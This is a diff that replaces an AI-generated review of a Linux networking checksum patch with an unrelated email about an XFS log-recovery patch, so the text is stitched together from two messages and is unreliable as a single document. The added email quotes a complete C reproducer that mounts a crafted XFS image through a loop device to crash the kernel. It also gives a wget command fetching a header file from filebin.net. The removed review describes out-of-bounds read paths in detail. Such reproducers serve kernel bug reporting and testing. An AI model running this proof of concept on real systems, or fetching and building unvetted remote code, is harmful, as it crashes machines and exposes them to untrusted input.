@@ -1,60 +1,101 @@
-Authentication-Results: smtp.subspace.kernel.org; arc=none smtp.remote-ip=100.103.45.18
-ARC-Seal: i=1; d=subspace.kernel.org; s=arc20261015; a=rsa-sha256; cv=none;
-	t=1798418512;
-	b=VvfLXmYYbTjuxeHuKPiU7typ5Kd3cCohQBsh7IgaQvVyjFMII6aEv4eDnWlG386oh8go
-	 sysOqxH7iOwyuRAdJmacteEg4Ra85EAVTWFkxq0mFxviAA285Z+rUsZclKnWoHwRE61oh
-	 8xN2nnTqXAO0hiRjyoFmbbsuH4IyPCWh/+KEbVq9YILw/V2pdqiHqlCD5LciN2U2G7R5G
-	 nnzwGTc8Skazh/UNX1QVyxyd1xON4fJtU3MBQEFP63CV0LE5t6dkOhF97c9kIjDMhftjB
-	 ECuMptGgZZE1HEjP55H9VxKB/domltL2rS9S4aMKmwrpHpqE65se3hNdvyUzYIPKFHA==
-ARC-Message-Signature: i=1; d=subspace.kernel.org; s=arc20261015;
-	a=rsa-sha256; c=relaxed/relaxed; t=1798418512;
-	h=Received:DKIM-Signature:Subject:From:To:Cc:Date:Message-ID:
-	 In-Reply-To:References:X-sashiko-severity:Content-Type:
-	 Content-Transfer-Encoding:MIME-Version;
-	bh=4UJ1uJvFVyWtVDUCyN6SoJ9Z5EI9Edg0BdSZyRm/3MY=;
-	b=htMAVJypkeLNzBGhDJKLfAn9N/+qs3enmddm4NFSJe8wO73a276nYgwDASFN0R1ekLRL
-	 dXTw+nl7Oeh0KDobZDUPEhIwb84ysb/6vQOYawAVg55z59DQUM2h0gswdrK7iEK3ljF1v
-	 eaIi4h9CkM1Vyts84BNmVo8GTImxBLytH13jEYbrEMC1j+TcASAdOy60o1wHCgNbMWG4W
-	 l9x2hdG1uzTUe/mGYZZBR/ecAz+4eS3xIRXymM+/Uqh8D+BA6ZyjS5682y7GC5C8NePLg
-	 Y03Lcbm9TRLsnqQT+bHWWiCerlpghkzUAXmF41cdpy0iFGAc6UsemH5e/yQO9srOC0A==
-ARC-Authentication-Results: i=1; smtp.subspace.kernel.org; 
-	dkim=pass header.d=kernel.org header.i=@kernel.org header.a=rsa-sha256 header.s=k20260515 header.b="ai/0jlez";
-	arc=none smtp.remote-ip=100.103.45.18
-Received: from smtp.kernel.org (quasi.space.kernel.org [100.103.45.18])
-	(using TLSv1.3 with cipher TLS_AES_256_GCM_SHA384 (256/256 bits)
-	 key-exchange X25519 server-signature ECDSA (prime256v1))
+Authentication-Results: smtp.subspace.kernel.org; arc=pass header.oldest-pass=0 smtp.remote-ip=209.85.214.178
+ARC-Seal: i=2; d=subspace.kernel.org; s=arc20261015; a=rsa-sha256; cv=pass;
+	t=1798418604;
+	b=f9nB2mWOhRNm1KD6FZ5vSJnDPdYuk/GiH9IkUlmsp3rmq+kwtP+yEkvXehDPmsAJBmZj
+	 X1Jy4cdDQpxuqE6q5ihQW8sKRFYhd0VblSIeYzhSfLmGpMhHR5i+P0fiMB0nl1/ZGoJsk
+	 Y8mcrDx8w67BiJJ/mFQw6S4KnfN/jNKBXmfCYn9n9VdBfNp6ECfm2uj5F7F1FgXlKqwen
+	 9n5NtPrCiRLsXtoKCpQAxfigKhj9qwhELWyd9zc9j59gvkThaE62EIWnsI6obz4yQtrSb
+	 3zw6hctR75HzjM17Kj4DVTtmo1G7wCjmkfbDSeOoPLu+vI9k8ov5tsrynma0s2n3p6g==
+ARC-Message-Signature: i=2; d=subspace.kernel.org; s=arc20261015;
+	a=rsa-sha256; c=relaxed/relaxed; t=1798418604;
+	h=DMARC-Filter:Received:DKIM-Signature:X-Google-DKIM-Signature:
+	 X-Forwarded-Encrypted:X-Gm-Message-State:X-Gm-Gg:X-Received:
+	 MIME-Version:References:In-Reply-To:From:Date:X-Gm-Features:
+	 Message-ID:Subject:To:Cc:Content-Type:Content-Transfer-Encoding;
+	bh=HJ2uh2fMWWcvZAfTW892RGLJIYeui9zM0bQ2sCNfyGk=;
+	b=FT+PWJMq0Hb5iZUApmvZyMZSpebgxvEi1Tkea5gevJbun1iUn6epZL2M7Jr+wPZ8vrOA
+	 Lt3onPqXrKcf9MdQAg/n7tAhniI8do9oj/18xK/NK/PnTMVHqN4X3aocvkrA1Oo2NSABy
+	 1cx01Bq4cHUlkoJ1jINXJJoaZjagAMs06VvnLcpPoLNOMxc0LxC4pnQEJBuNWilZj2huZ
+	 66c+2CkNFvS5h/MRI2kXHNnogK4ZH4+bo0okrdFvmi07GutZ4vok4l82RqNvkjhaxsRrV
+	 wCS8pakKJOrVBK3QC0naQjJu9Y18LWlf8Lw7ZDK3pqquqoqbq06/Fy8v1LTJbMq8QwQ==
+ARC-Authentication-Results: i=2; smtp.subspace.kernel.org; 
+	dmarc=pass header.from=asu.edu;
+	spf=pass smtp.mailfrom=asu.edu;
+	dkim=pass header.d=asu.edu header.i=@asu.edu header.a=rsa-sha256 header.s=google header.b=QFZidaHz;
+	arc=pass header.oldest-pass=0 smtp.remote-ip=209.85.214.178
+Received: from mail-pl1-f178.google.com (mail-pl1-f178.google.com [209.85.214.178])
+	(using TLSv1.3 with cipher TLS_AES_128_GCM_SHA256 (128/128 bits)
+	 key-exchange X25519 server-signature ECDSA (prime256v1) server-digest SHA256)
 	(No client certificate requested)
-	by smtp.subspace.kernel.org (Postfix) with ESMTPS id 8ED13606A31F;
-	Mon, 28 Dec 2026 00:41:52 +0000 (UTC)
+	by smtp.subspace.kernel.org (Postfix) with ESMTPS id 085D2606A31F
+	for <linux-kernel@vger.kernel.org>; Mon, 28 Dec 2026 00:43:22 +0000 (UTC)
+DMARC-Filter: OpenDMARC Filter v1.4.2 smtp.subspace.kernel.org 085D2606A31F
+Authentication-Results: smtp.subspace.kernel.org; dmarc=pass (p=none dis=none) header.from=asu.edu
+Authentication-Results: smtp.subspace.kernel.org; spf=pass smtp.mailfrom=asu.edu
 Authentication-Results: smtp.subspace.kernel.org;
-	dkim=pass (2048-bit key) header.d=kernel.org header.i=@kernel.org header.a=rsa-sha256 header.s=k20260515 header.b=ai/0jlez
-Received: by smtp.kernel.org (Postfix) with ESMTPSA id BEAB71F000D9;
-	Mon, 28 Dec 2026 00:41:51 +0000 (UTC)
-DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed; d=kernel.org;
-	s=k20260515; t=1798418512;
-	bh=4UJ1uJvFVyWtVDUCyN6SoJ9Z5EI9Edg0BdSZyRm/3MY=;
-	h=Subject:From:To:Cc:Date:In-Reply-To:References;
-	b=ai/0jlez1+RhBi6BybmQcUG2dzYQ4RHp0HgIYmVEmmwH23lN6sgK72F801ZI3s7oh
-	 KZ7jqlLVc/DtSMCc+RqE7ksiSSAitvBzGFfdr5Y0fKGvrCiavysgzgCeejoCcYTyQx
-	 eYfsugzGa1P8w+YfNr3emp3kglBFA+qrh6SCtwmyNPUOioVDOFJmT1KfL8uc8pid2e
-	 hdmAaHvdCySDo2vjtay5gc1+8tniPPAD3GjuC8J3WOy2Bsq0o3YPmnKDUURc8dLQVj
-	 9Bo8nKO4HeRe9rsQxyzfKV6NzXpYumgMyobx1GZhN3S2IpuE2vZReZk3NLBBLmWTdu
-	 sez9zy0oJVXtA==
-Subject:
- Re: [PATCH net] net: gso: fall back to skb_segment for a misplaced csum_start
-From: netdev-bot+sashiko@kernel.org
-To: xmei5@asu.edu
-Cc: davem@davemloft.net, edumazet@kernel.org, kuba@kernel.org,
- pabeni@redhat.com, willemb@google.com, horms@kernel.org, nbd@nbd.name,
- netdev@vger.kernel.org, linux-kernel@vger.kernel.org,
- co+827bbd373380a2af@bugs.sh, stable@vger.kernel.org
-Date: Mon, 28 Dec 2026 00:41:51 +0000
-Message-ID: <179841851127.179043.14660182369014960443@kernel.org>
-In-Reply-To: <20261224002314.3266624-1-xmei5@asu.edu>
-References: <20261224002314.3266624-1-xmei5@asu.edu>
-X-sashiko-severity: High
-Content-Type: text/plain; charset="utf-8"
-Content-Transfer-Encoding: 8bit
+	dkim=pass (2048-bit key) header.d=asu.edu header.i=@asu.edu header.a=rsa-sha256 header.s=google header.b=QFZidaHz
+Received: by mail-pl1-f178.google.com with SMTP id d9443c01a7336-2f74b3a1c2bso32914105ad.1
+        for <linux-kernel@vger.kernel.org>; Sun, 27 Dec 2026 16:43:22 -0800 (PST)
+ARC-Seal: i=1; a=rsa-sha256; t=1798418602; cv=none;
+        d=google.com; s=arc-20260327;
+        b=OCngpKZJX/j+b25vHRk8ONkJdbNOtl4Y/+juQcWDuCCGrm3dWv+CctyKZ1zXWNeH3h
+         V8ahcbCtIh23AWWNPteybWhPp423VZou/1ZnLOutooeSEoofv7/VqT1ha83hg5osUQwf
+         Pp0UEWKlSJ0Z3JESfLmJh8JUVsrETLtfZdTtkEjv7Rn/q7U4x3vJ3cRL2SgvCfbkO6uA
+         KWfT8yhdHbSfDbj44KMdmn7Sn1RIP5onioP5hctQhXwDrgo2JoHg8caw9We8nPvqXNGd
+         wHuJYG3VYTY+g4kgvQ1wcN3QZ09bLqavPhTlFGTV1H41s57Vtz+V6VIrDQkx7e8AhLUm
+         YU9A==
+ARC-Message-Signature: i=1; a=rsa-sha256; c=relaxed/relaxed; d=google.com; s=arc-20260327;
+        h=content-transfer-encoding:cc:to:subject:message-id:date:from
+         :in-reply-to:references:mime-version:dkim-signature;
+        bh=HJ2uh2fMWWcvZAfTW892RGLJIYeui9zM0bQ2sCNfyGk=;
+        fh=9HVJqdlCjE8Iz/3+v3TNP/jerAWDoQUGO4GzpY3f2V4=;
+        b=SIAC87i/N+IjgEX9HBCMCAoS4Y1LoPZCfVdO6gp7AQhRNEE09e0q/tMdDuNkOtldTq
+         0VewfobrTWeW8aeUVgZBoVHUe+oW+uOjn6AJZu3/sGQbj9riD0oVcpCSoIx66Mp1bDtJ
+         tR+7PScwO5C4Ed65nnKx7CTkqSr3Li9v+Doq0H5GQTFMp8Xv/WKvu2ZGfKJzNHokidDg
+         MWBdm2fZECE+1y4rosq0YxVCIikzF5xc5JJLLhCyic/WHbKwPV98YJP4NXiDXYs894el
+         kyxqj2qJxEL695GB0FmINuZL60JSbKbTT+PZmEp60QgwQcF2ARwvC7TfMSrjaTwusU3L
+         iOvg==;
+        darn=vger.kernel.org
+ARC-Authentication-Results: i=1; mx.google.com; arc=none
+DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
+        d=asu.edu; s=google; t=1798418602; x=1799023402; darn=vger.kernel.org;
+        h=content-transfer-encoding:content-type:cc:to:subject:message-id
+         :date:from:in-reply-to:references:mime-version:from:to:cc:subject
+         :date:message-id:reply-to:content-type;
+        bh=HJ2uh2fMWWcvZAfTW892RGLJIYeui9zM0bQ2sCNfyGk=;
+        b=QFZidaHzeU/tDsLL3kxRlrYDMIHpmvaoASpBj0F3eDAbAsbQ6Fp4Tx8T14B4wAA+2c
+         awKjOZkk7XXjP3t6q79jAFaCc2bxL1+yi6Ah7JSQyQHAASkopGOBV2r04u0b/Gwx+ZR5
+         2zVdyl1hqap5PhQg0d3IOUkKy+I63isiwUuFWmHbrhXdjhwZ8mdxuduxCMaqmNZNez/9
+         ZfuPwzGUlpbz1VTYHmumOIBZFmFHyrom+TqAaxTvqjq5U3J7AwXCsNUY2V1RcZDCoA0g
+         ryv1Z+cgGnJvIy6afb6hctakaCYvfqesf+lc1zXB/WjZe6KvTx4B0rcEFmcSBGWqH/xP
+         Q/Uw==
+X-Google-DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
+        d=1e100.net; s=20260707; t=1798418602; x=1799023402;
+        h=content-transfer-encoding:content-type:cc:to:subject:message-id
+         :date:from:in-reply-to:references:mime-version:x-gm-gg
+         :x-gm-message-state:from:to:cc:subject:date:message-id:reply-to
+         :content-type;
+        bh=HJ2uh2fMWWcvZAfTW892RGLJIYeui9zM0bQ2sCNfyGk=;
+        b=0I6FCYOEp2C/M8ozWt7zEEKdvxhGxZe1z2iNsEaBMwWY5S/tT6gUh9MX4oBpyS6c+P
+         D0BUXhUk4O0F2VYlJfx+BCpOGyKN3LxPJH00Efd7mlG558bpijkdk/edcqN82WNzGyDQ
+         8SlNZODVc7WFUEQyp7wfFUXipXgyYsaU+NqngUAP5xzmVrEFmiJ+qQZToGB0LOsqwiEM
+         ok81/H1nqBrTLvu1VphNMBqldJ72MeV60jr1tJEtyBecuyP1DF8f01976Mu/cCiuKZYd
+         QCyO/av0xNRtvowwzwg9uqxFJ8sS9uSWxw4dOnyu1JJY4sKFIjxXCghM18LlWoZCq5Kx
+         09LA==
+X-Forwarded-Encrypted: i=1; AL+hErGZtYw0+P9vav9yo3gmOXWYSWK7W0QtChmzqyb/VcCmYyp95JbUImQ4lpJSs8MA4zfc/QLW9rw9dNdheZE=@vger.kernel.org
+X-Gm-Message-State: AB4q+uGTVgZz4iayYWb55oqxbQ/CTCaETcuXKYnTcgd3M9OVoZKFVkjw
+	ZJCgY9A+OTl3qi+4TMQ5dAeKbI6SOkBczcHKEBb+IBJe/oLH6livpG3/KGaBisjfISpBlw1Dr0c
+	K1yyRMj1i4selB1ReI5WrN64Ndrmwf3G+VrECs6zQ
+X-Gm-Gg: AZFdTZcZBe8Q/5c1rL55XXmoS5sbcIHxcWdU93h8lOqZQaVUBJ7B4BfpAj8pPz7s3Af
+	m9mnZ+rxSVdCSXs1uf3zHVaZ2N9r5r64+35lwzpd9WU6DoHfR0eyJXn865qcwLt5WkOHZa+Snq9
+	K3deJBcHPcONlOwvqqCvqp0FXHj8vTERnNbsBXoHZjIXtn3UKdYiMFImzie7KcxbmtbvnNVBn2r
+	wooHDqlt+BdEZBpjx64LAKGzqxHBy/VKmdj5HAG7SxFcLGBNaSdS7UBucyndG5HhfzDMBA1r0Gx
+	6mFGlFA3q9OD/5WtFZ2F/kANU/lQjd5RrMiyG+dW4hybVRpZBFXL4Tnp3JRtBrBACuCfgQftw4n
+	0ihiilKP0dnxH1Altt/7HBMQBK89hPHB2wP22Lffh6QdLLlZeEwiSAhNqH5qSKcOBKuAUwMAM8m
+	YB+87+dhlzNnZZ/J6fKuSy9IdAijviWSLYTQ==
+X-Received: by 2002:a17:90b:560d:b0:3bc:c13:ebce with SMTP id
+ 98e67ed59e1d1-3bc0c13ed26mr9731021a91.57.1798418602262; Sun, 27 Dec 2026
+ 16:43:22 -0800 (PST)
 X-Mailing-List: linux-kernel@vger.kernel.org
 List-Id: <linux-kernel.vger.kernel.org>
 List-Post: <mailto:linux-kernel@vger.kernel.org>
@@ -64,219 +105,162 @@ List-Unsubscribe: <mailto:linux-kernel+unsubscribe@vger.kernel.org>
 List-Owner: <mailto:linux-kernel+owner@vger.kernel.org>
 Precedence: list
 MIME-Version: 1.0
+References: <20260712220854.3131445-1-xmei5@asu.edu> <alSr3bJ8yow3ID9K@infradead.org>
+ <CAPpSM+QN-6pgBYLfyYVmBr1b1gXsuOgTci-4V8qwd4wewzf4Mw@mail.gmail.com>
+In-Reply-To: <CAPpSM+QN-6pgBYLfyYVmBr1b1gXsuOgTci-4V8qwd4wewzf4Mw@mail.gmail.com>
+From: Xiang Mei <xmei5@asu.edu>
+Date: Sun, 27 Dec 2026 17:43:11 -0700
+X-Gm-Features: Aa3M54oZjKJ53mCS99pfqF7HKAXGUmIL3fKLucu1ZAHMFuCuE-5stIRkhhyfNSY
+Message-ID: <CAPpSM+RhYHhzpjMb2C2wUAdDRrz7GhZgyj2=gET_y5Txd_fLFg@mail.gmail.com>
+Subject: Re: [PATCH] xfs: reject log continuation for a header-only item in recovery
+To: Christoph Hellwig <hch@infradead.org>
+Cc: Carlos Maiolino <cem@kernel.org>, linux-xfs@vger.kernel.org, linux-kernel@vger.kernel.org, 
+	bestswngs@gmail.com
+Content-Type: text/plain; charset="UTF-8"
+Content-Transfer-Encoding: quoted-printable
 
-Thank you for your contribution! Sashiko AI review found 4 potential
-issue(s) to consider.
-
-Critical: 0 · High: 3 · Medium: 0 · Low: 1
-
-If you believe none of the issues are legitimate, please reply to each
-issue of Medium severity or higher and explain why the AI is wrong.
-If any of them are legitimate and you plan to respin, please let patchwork
-know by including "pw-bot: cr" as a separate line at the end of your reply
-(one such reply per series is enough).
-
-- [High] The fix is incomplete because the new test in
-  skb_gso_fraglist_ok() (include/net/gso.h:72-74) validates only…
-- [High] The new false return in skb_gso_fraglist_ok()
-  (include/net/gso.h:72-74) treats every CHECKSUM_PARTIAL head whose…
-- [High] The new test checks csum_start against the transport header on
-  the head skb only, but skb_segment_list() can make the two diverge on…
-- [Low] net: gso: inaccurate Fixes trailer citing 89add40066f9
-
---
-
-net: gso: fall back to skb_segment for a misplaced csum_start
-
-This commit adds a test to skb_gso_fraglist_ok() so that a CHECKSUM_PARTIAL
-fraglist skb whose csum_start does not point at the transport header is no
-longer passed to skb_segment_list(). Such skbs take the skb_segment()
-fallback instead. The goal is to stop lco_csum() from reading out of bounds
-on frag_list members that inherited a bad csum_start from the head.
-
-> diff --git a/include/net/gso.h b/include/net/gso.h
-> index 6cf6a6dee234c..df7f20e0af92d 100644
-> --- a/include/net/gso.h
-> +++ b/include/net/gso.h
-> @@ -69,6 +69,10 @@ static inline bool skb_gso_fraglist_ok(const struct sk_buff *skb,
->  	    !can_checksum_protocol(features, proto))
->  		return false;
->  
-> +	if (skb->ip_summed == CHECKSUM_PARTIAL &&
-> +	    skb_checksum_start(skb) != skb_transport_header(skb))
-
-[Severity: Low]
-This isn't a bug in the code, but is the first Fixes: tag accurate?
-
-    Fixes: 89add40066f9 ("net: drop bad gso csum_start and offset in
-    virtio_net_hdr")
-
-That commit added the csum_start versus transport header tests to
-tcp_gso_segment() and __udp_gso_segment(), and the csum_offset
-validation for GSO packets in virtio_net_hdr_to_skb(). It did not touch
-tcp4_gso_segment(), tcp6_gso_segment() or skb_segment_list(), so it does
-not appear to have introduced the fraglist problem described in the
-commit message.
-
-The unchecked fraglist paths look older than that:
-
-  - For TCP, the early return into __tcp4_gso_segment_list() and
-    __tcp6_gso_segment_list() came with bee88cd5bd83 ("net: add support
-    for segmenting TCP fraglist GSO packets").
-
-  - For UDP, CHECKSUM_PARTIAL has been preserved on fraglist GRO skbs
-    since f0b8c3034556 ("udp: do not transition UDP GRO fraglist partial
-    checksums to unnecessary"), on top of 9fd1ff5d2ac7 ("udp: Support
-    UDP fraglist GRO/GSO."). b128ed5ab273, which is already cited, then
-    exempted SKB_GSO_FRAGLIST from the __udp_gso_segment() test.
-
-The sibling test in skb_gso_fraglist_ok() from ab5b219a7340 ("net: gso:
-fall back to skb_segment when fraglist cannot satisfy checksum") cited
-9fd1ff5d2ac7 and bee88cd5bd83.
-
-Since this is also marked for stable, a tag pointing at the wrong commit
-can mislead the tooling and people deciding which trees need the
-backport.
-
-Would it make sense to replace the 89add40066f9 tag with bee88cd5bd83
-for the TCP side, and to add f0b8c3034556 next to b128ed5ab273 for the
-UDP side? If 89add40066f9 was cited on purpose, could the commit message
-explain how it contributes to the fraglist case?
-
-[Severity: High]
-Should this test in skb_gso_fraglist_ok() also validate csum_offset? It is
-controlled by the source in the same way as csum_start, and
-skb_segment_list() copies it from the head to every frag_list member through
-__copy_skb_header().
-
-For a packet with VIRTIO_NET_HDR_GSO_NONE and NEEDS_CSUM,
-__virtio_net_hdr_to_skb() only relies on skb_partial_csum_set(), which bounds
-the offset against that packet's own linear length:
-
-net/core/skbuff.c:skb_partial_csum_set() {
-    ...
-	if (unlikely(csum_start >= U16_MAX || csum_end > skb_headlen(skb))) {
-    ...
-}
-
-udp_gro_receive_segment() and tcp_gro_receive() then compare ip_summed and
-csum_level when merging a shorter last packet, but not csum_offset.
-
-Take a head of about 1450 linear bytes with csum_start equal to its transport
-header and csum_offset around 1400. It passes the new test, and a much
-shorter last member inherits the same csum_offset.
-
-If that member goes out through a GRE device with checksums enabled that
-segments before xmit, can this still read past the end of the member's skb
-head?
-
-gre_build_header()
-  lco_csum()
-	partial = ~csum_unfold(*(__force __sum16 *)(csum_start +
-						    skb->csum_offset));
-
-This looks like the same dereference as in the KASAN report, reached through
-a different virtio_net_hdr field. The two bytes read are also folded into the
-transmitted outer GRE checksum.
-
-Could the gate also require csum_offset to match
-offsetof(struct udphdr, check) or offsetof(struct tcphdr, check), depending
-on gso_type? The UDP and TCP fallbacks already rewrite csum_offset.
-
-[Severity: High]
-Is checking only the head skb in skb_gso_fraglist_ok() enough here?
-skb_segment_list() can make csum_start and transport_header diverge on each
-member even when they are equal on the head:
-
-net/core/skbuff.c:skb_segment_list() {
-    ...
-		len_diff = skb_network_header_len(nskb) - skb_network_header_len(skb);
-		__copy_skb_header(nskb, skb);
-
-		skb_headers_offset_update(nskb, skb_headroom(nskb) - skb_headroom(skb));
-		nskb->transport_header += len_diff;
-    ...
-}
-
-len_diff is applied to transport_header but not to csum_start.
-
-If the head's IPv6 header chain grew after GRO, len_diff is negative. This
-can happen with inline SRv6 insertion in __seg6_do_srh_inline() or IOAM6
-insertion in ioam6_do_inline(). Both push the new header on the head only,
-and neither sets SKB_GSO_DODGY or skb->encapsulation, so the head still
-passes every test in this function.
-
-Each member then ends up with:
-
-    csum_start = transport_header + inserted header length
-
-On a GRE device with checksums enabled that segments before xmit, would
-lco_csum() then read the checksum field from the wrong place and run
-csum_partial() up to the wrong csum_start?
-
-For a short member that goes past the packet data, and with a large enough
-inserted header it could go past the slab object. On other checksum offload
-devices, the checksum would be computed from and stored at the wrong offset.
-No malformed csum_start from the source is needed for this.
-
-Could skb_segment_list() re-derive csum_start from the member's final
-transport_header? Alternatively, could the gate reject skbs whose head and
-frag_list network header lengths differ? The second option would also cover
-the members not receiving the inserted extension header.
-
-> +		return false;
-
-[Severity: High]
-Can this return false cause a regression for valid UDP tunnel traffic, where
-csum_start points at an inner L4 header?
-
-A virtio guest sending VXLAN or Geneve with inner checksum offload exports
-the inner csum_start through virtio_net_hdr_from_skb(). On the host, a
-packet without a tunnel GSO type keeps skb->encapsulation at 0, so this
-guard in udp_gro_receive() does not stop it from being aggregated:
-
-	if (skb->encapsulation)
-		goto out;
-
-With rx-gro-list enabled, no local tunnel socket and a non-zero outer UDP
-checksum, equal-sized packets are merged into a fraglist skb. At GSO time
-csum_start is not the outer transport header, so the new test sends the skb
-to the fallback:
-
-net/ipv4/udp_offload.c:__udp_gso_segment() {
-    ...
-		gso_skb->csum_start = skb_transport_header(gso_skb) - gso_skb->head;
-		gso_skb->csum_offset = offsetof(struct udphdr, check);
-		gso_skb->ip_summed = CHECKSUM_PARTIAL;
-    ...
-}
-
-This replaces the pending inner checksum request without resolving it first.
-
-Would each segment then be sent with only the pseudo-header seed in its inner
-checksum field, under a valid outer UDP checksum, so that the receiver drops
-the inner packet?
-
-Before this patch, on an egress device that passes can_checksum_protocol(),
-skb_segment_list() kept the inner csum_start and csum_offset on each member
-and the checksum was completed later.
-
-The commit message says:
-
-> Returning false rather than -EINVAL keeps the packet: every fallback
-> path re-derives csum_start before anything reads it
-
-In this case, doesn't re-deriving csum_start discard the checksum the source
-asked for?
-
-Could the pending checksum be resolved per member before the fallback, for
-example with skb_checksum_help(), or could such packets be kept out of
-fraglist aggregation in GRO?
-
-> +
->  	return true;
->  }
+On Tue, Jul 14, 2026 at 6:02=E2=80=AFPM Xiang Mei <xmei5@asu.edu> wrote:
 >
+> On Mon, Jul 13, 2026 at 2:12=E2=80=AFAM Christoph Hellwig <hch@infradead.=
+org> wrote:
+> >
+> > On Sun, Jul 12, 2026 at 03:08:54PM -0700, Xiang Mei wrote:
+> > > On an XLOG_WAS_CONT_TRANS op, xlog_recover_add_to_cont_trans() extend=
+s the
+> > > tail item's last region via item->ri_buf[item->ri_cnt-1] without chec=
+king
+> > > that the item has one. A header-only item, created by
+> > > xlog_recover_add_to_trans() when a transaction's first op is a bare
+> > > sizeof(struct xfs_trans_header) op carrying XFS_TRANS_HEADER_MAGIC, s=
+its on
+> > > r_itemq with ri_cnt =3D=3D 0 and ri_buf =3D=3D NULL. A crafted log wh=
+ose ops are
+> > > XLOG_START_TRANS, that header op, then XLOG_WAS_CONT_TRANS thus
+> > > dereferences ((struct kvec *)NULL)[-1] and faults during mount(2) log
+> > > recovery of an untrusted XFS image.
+> > >
+> > > A valid XLOG_WAS_CONT_TRANS only follows a region written with
+> > > XLOG_CONTINUE_TRANS, so ri_cnt >=3D 1 always holds for a real log. Re=
+ject the
+> > > ri_cnt =3D=3D 0 case as corruption with -EFSCORRUPTED, which the call=
+er already
+> > > propagates to abort recovery.
+> >
+> > Looks good:
+> >
+> > Reviewed-by: Christoph Hellwig <hch@lst.de>
+> >
+> > Can you share your code to generate these malformed logs?  Because it
+> > would be really useful  to test these conditions regularly in xfstests.=
+.
+> >
+>
+> Of course. Here is some information to reproduce the bug:
+>
+> 1. CONFIGS:
+> ```
+> CONFIG_XFS_FS=3Dy
+> CONFIG_BLK_DEV_LOOP=3Dy
+> CONFIG_BLK_DEV_LOOP_MIN_COUNT=3D0
+> CONFIG_TMPFS=3Dy
+> CONFIG_KASAN=3Dy
+> CONFIG_KASAN_INLINE=3Dy
+> ```
+>
+> 2. Reproducer (gcc ./exp.c -o ./exploit -lpthread -static -lz -w)
+> ```c
+> #define _GNU_SOURCE
+> #include <stdio.h>
+> #include <stdlib.h>
+> #include <string.h>
+> #include <fcntl.h>
+> #include <unistd.h>
+> #include <errno.h>
+> #include <sys/ioctl.h>
+> #include <sys/mount.h>
+> #include <sys/stat.h>
+> #include <sys/types.h>
+> #include <sys/sysmacros.h>
+> #include <linux/loop.h>
+> #include <zlib.h>
+>
+> #include "img_blob.h"
+>
+> #define IMG_PATH  "/tmp/poc.img"
+> #define MNT_PATH  "/tmp/mnt"
+>
+> static void die(const char *m) { perror(m); exit(1); }
+>
+> static void inflate_image(void)
+> {
+>     unsigned char *out =3D malloc(IMG_ORIG_SIZE);
+>     if (!out) die("malloc");
+>
+>     z_stream zs;
+>     memset(&zs, 0, sizeof(zs));
+>     zs.next_in =3D (unsigned char *)img_gz;
+>     zs.avail_in =3D img_gz_len;
+>     zs.next_out =3D out;
+>     zs.avail_out =3D IMG_ORIG_SIZE;
+>
+>     if (inflateInit2(&zs, 15 + 16) !=3D Z_OK) die("inflateInit2");
+>     if (inflate(&zs, Z_FINISH) !=3D Z_STREAM_END) die("inflate");
+>     inflateEnd(&zs);
+>
+>     int fd =3D open(IMG_PATH, O_RDWR | O_CREAT | O_TRUNC, 0644);
+>     if (fd < 0) die("open img");
+>     if (write(fd, out, zs.total_out) !=3D (ssize_t)zs.total_out) die("wri=
+te img");
+>     close(fd);
+>     free(out);
+> }
+>
+> int main(void)
+> {
+>     char loopdev[64];
+>
+>     inflate_image();
+>     mkdir(MNT_PATH, 0755);
+>
+>     int ctl =3D open("/dev/loop-control", O_RDWR);
+>     int devnr =3D ioctl(ctl, LOOP_CTL_GET_FREE);
+>     close(ctl);
+>     snprintf(loopdev, sizeof(loopdev), "/dev/loop%d", devnr);
+>
+>     int filefd =3D open(IMG_PATH, O_RDWR);
+>     if (filefd < 0) die("open img for loop");
+>
+>     int loopfd =3D open(loopdev, O_RDWR);
+>     if (loopfd < 0) die("open loopdev");
+>     if (ioctl(loopfd, LOOP_SET_FD, filefd) < 0) die("LOOP_SET_FD");
+>     close(filefd);
+>
+>     mount(loopdev, MNT_PATH, "xfs", 0, "");
+>
+>     umount(MNT_PATH);
+>     ioctl(loopfd, LOOP_CLR_FD, 0);
+>     close(loopfd);
+>     return 0;
+> }
+>
+> ```
+>
+> Please compile after `wget https://filebin.net/68g43o706i6a5qw5/img_blob.=
+h`
+> Please tell me if you need more information to reproduce the bug.
+>
+> Xiang
 
--- 
-Sashiko AI review · https://netdev-ai.bots.linux.dev/sashiko/#/patchset/20261224002314.3266624-1-xmei5%40asu.edu
+Hi XFS maintainers,
+
+Just a gentle follow-up on this patch. I confirmed that the crash is
+still reproducible on the latest XFS upstream, even after Weiming's
+patch landed:
+2094dab19d45 ("xfs: fail recovery on a committed log item with no regions")
+As mentioned earlier, the two patches address different recovery paths
+and are complementary.
+
+Thanks for your time and review! I'd be happy to address them and send
+a revised version if needed.
+
+Xiang
